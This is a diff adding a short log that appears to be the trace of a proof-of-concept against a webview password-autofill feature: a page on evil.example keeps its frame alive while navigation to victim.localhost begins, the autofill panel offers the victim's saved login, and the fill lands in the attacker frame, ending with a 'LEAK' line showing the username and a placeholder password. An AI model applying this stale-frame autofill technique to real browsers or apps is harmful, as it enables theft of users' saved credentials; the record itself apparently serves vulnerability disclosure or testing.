@@ -1,0 +1,12 @@
+[ 0.19] didStartProvisionalNavigation url=http://evil.example/evilA2.html
+[ 0.34] didCommit url=http://evil.example/evilA2.html
+[ 0.34] didFinish url=http://evil.example/evilA2.html
+[ 0.68] didStartProvisionalNavigation url=http://victim.localhost/slow?t=12
+[ 1.25] msg fieldFocused from frame origin=http://evil.example:0 main=true | webView.url=http://victim.localhost/slow?t=12
+[ 1.25]   native: PANEL SHOWN listing ["victim.localhost (victim@example.com)"] for fieldID 1
+[ 4.45]   native accept: re-check passed (url=http://victim.localhost/slow?t=12); filling fieldID 1 in stored frame
+[ 4.45]   [diag] stored frame now runs: success(http://evil.example/evilA2.html activeElement=pw hasFocus=false)
+[ 4.45] msg fieldBlurred from frame origin=http://evil.example:0 main=true | webView.url=http://victim.localhost/slow?t=12
+[ 4.45]   fill returned success(1)
+[ 9.72] done
+LEAK on evil.example: A=http://evil.example/evilA2.html user=victim@example.com pw=S3CRET-BANK-PW
